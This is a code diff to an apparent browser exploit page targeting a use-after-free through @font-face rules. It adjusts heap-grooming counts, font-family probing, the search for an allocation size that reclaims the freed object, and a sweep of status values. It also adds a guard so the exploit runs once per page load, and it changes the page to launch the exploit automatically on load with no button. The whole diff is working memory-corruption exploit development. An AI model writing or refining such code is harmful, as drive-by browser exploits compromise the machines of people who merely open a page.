@@ -86,8 +86,8 @@
   /* Rules inserted around the UAF rule. They shape the rule array and keep the
      allocator busy; they are not the payload. */
   var FILLER_RULES = intArg("fill", 0x20);
-  var PER_SIZE = intArg("per", 4);
-  var ROUNDS = intArg("rounds", 3);
+  var PER_SIZE = intArg("per", 1);
+  var ROUNDS = intArg("rounds", 1);
 
   var UAF_RULE =
     "@font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; }";
@@ -359,12 +359,23 @@
     log("=== stage 0b: which local families resolve ===");
     var picked = null;
     var forced = Q.get("family");
-    var probes = forced ? [forced] : FAMILIES;
+    var probes;
+    if (forced) {
+      probes = [forced];
+    } else {
+      /* the reference rule is local(Helvetica), and 14.04 resolves it. try that
+         one alone first: every failed probe is a load this browser has to pay
+         for, and the page budget is measured in loads, not bytes. */
+      probes = ["Helvetica"].concat(FAMILIES.filter(function (f) { return f !== "Helvetica"; }));
+    }
     for (var i = 0; i < probes.length; i++) {
       var pr = await probeFamily(probes[i], Math.min(timeoutMs, 1500));
       log("  " + pr.family + ": " +
         (pr.ok ? "resolves, " + pr.count + " face(s)" : "no (" + (pr.error || "0 faces") + ")"));
-      if (pr.ok && picked === null) picked = pr.family;
+      if (pr.ok) {
+        picked = pr.family;
+        break;
+      }
     }
     return picked;
   }
@@ -380,9 +391,22 @@
   }
 
   /* the whole size search, one page, no navigation */
+  var RUN = false;
+
   async function runMixed() {
-    var timeoutMs = intArg("stimeout", 900);
+    var timeoutMs = intArg("stimeout", 1200);
     var status = hexArg("status", 0x7a);
+
+    /* a second press in the same document stacks another leak on top of the
+       first, and the browser cannot take the pile. one run per page load. */
+    if (RUN) {
+      log("");
+      log("this document already ran. reload the page before running again --");
+      log("every run leaves one unsettled load behind and they do not free.");
+      say("reload first", "bad");
+      return;
+    }
+    RUN = true;
 
     if (reportCaps()) {
       say("stylesheet broken", "bad");
@@ -400,6 +424,8 @@
     log("");
     log("=== mixed sweep: " + MIX.length + " sizes, " + PER_SIZE +
       " per size, " + ROUNDS + " rounds, status=0x" + status.toString(16) + " ===");
+    log("  budget: " + (MIX.length * PER_SIZE) + " buffers per trigger, " +
+      ROUNDS + " trigger(s) for the size search");
 
     var plan = planOf(MIX);
     var hit = null;
@@ -424,7 +450,8 @@
     log("=== size 0x" + hit.size.toString(16) + " reclaims, sweeping m_status ===");
     var win = null;
     var single = planOf([hit.size]);
-    for (var st = 0; st < STATUSES.length; st++) {
+    var cand = Math.min(STATUSES.length, intArg("cand", 4));
+    for (var st = 0; st < cand; st++) {
       var r2 = await attemptPlan(single, STATUSES[st], Math.max(timeoutMs, 1500), fam);
       saveRun("st-0x" + STATUSES[st].toString(16), r2);
       log("  status 0x" + STATUSES[st].toString(16) + ": " + oneLine(r2));
@@ -449,8 +476,15 @@
 
   /* one band from SETS, for when the mixed run has to be stepped manually */
   async function runBand(band) {
-    var timeoutMs = intArg("stimeout", 900);
+    var timeoutMs = intArg("stimeout", 1200);
     var status = hexArg("status", 0x7a);
+    if (RUN) {
+      log("");
+      log("this document already ran. reload the page before running again.");
+      say("reload first", "bad");
+      return;
+    }
+    RUN = true;
     if (reportCaps()) {
       say("stylesheet broken", "bad");
       return;
@@ -486,6 +520,13 @@
     var timeoutMs = intArg("timeout", 2000);
     var famArg = Q.get("family") || null;
 
+    if (RUN) {
+      log("");
+      log("this document already ran. reload the page before running again.");
+      say("reload first", "bad");
+      return;
+    }
+    RUN = true;
     if (reportCaps()) {
       say("stylesheet broken", "bad");
       return;
@@ -535,15 +576,12 @@
     var mode = Q.get("mode");
     var go = Q.get("go");
 
+    /* no UI. the page starts its own run on load; the log is the only output.
+       ?report=1 still reads back the store, ?go=1|2|3 still forces a band and
+       ?single=0xNN still forces one size, all without a button to press. */
     if (Q.get("report") === "1" || mode === "report") {
       say("report", "");
       finish();
-      return;
-    }
-
-    if (go === "all" || go === "mix") {
-      say("sweeping", "run");
-      runMixed();
       return;
     }
 
@@ -553,14 +591,14 @@
       return;
     }
 
-    if (Q.get("auto") === "1" || mode === "single") {
+    if (Q.get("single") !== null || Q.get("size") !== null || mode === "single") {
       say("running", "run");
       runSingle();
       return;
     }
 
-    say("idle", "");
-    log("press FIND SIZE, or use a link above.");
+    say("sweeping", "run");
+    runMixed();
   }
 
   window.uaf1404 = {
